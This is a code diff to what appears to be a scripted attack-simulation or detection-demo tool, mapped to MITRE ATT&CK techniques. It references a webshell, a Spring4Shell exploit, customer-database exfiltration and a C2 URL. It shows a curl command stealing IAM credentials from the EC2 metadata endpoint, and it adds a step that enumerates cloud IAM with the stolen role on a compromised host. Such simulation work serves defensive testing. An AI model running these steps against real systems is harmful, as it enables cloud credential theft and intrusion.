@@ -9,6 +9,7 @@ import {
   runWebshell,
   exploitSpring4shell,
   exfiltrateCustomerDb,
+  enumerateCloudIam,
 } from "./tools.js";
 import { DB, VICTIM, TARGET_URL, C2_URL } from "./config.js";
 
@@ -66,6 +67,18 @@ export async function runScripted() {
     'echo "role: $ROLE"; ' +
     'curl -s -m 3 -H "X-aws-ec2-metadata-token: $TOKEN" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE" 2>&1';
   await show("imds", imds);
+
+  // 3c-2. Cloud discovery — enumerate IAM with the stolen instance role.
+  // Installs the AWS CLI on the compromised host (tomcat sudo foothold) and runs
+  // sts/iam calls; the CLI auto-loads the instance role from IMDS. A least-priv
+  // role returns AccessDenied — still real, CloudTrail-logged recon (Cortex Cloud
+  // signal). MITRE T1580 / T1087.004 / T1069.003.
+  report("Cloud Discovery — IAM enumeration (T1580/T1087.004/T1069.003)", "Enumerating IAM roles/policies with the stolen instance role");
+  const iam = await enumerateCloudIam();
+  for (const [label, out] of Object.entries(iam)) {
+    const body = out ? (out.includes("\n") ? "\n   " + out.replace(/\n/g, "\n   ") : " " + out) : " (no output)";
+    console.log(`   ${label}:${body}`);
+  }
 
   // 3d. Container escape reconnaissance.
   report("Container Escape recon (T1611)", "Probing for a way out of the container onto the node");
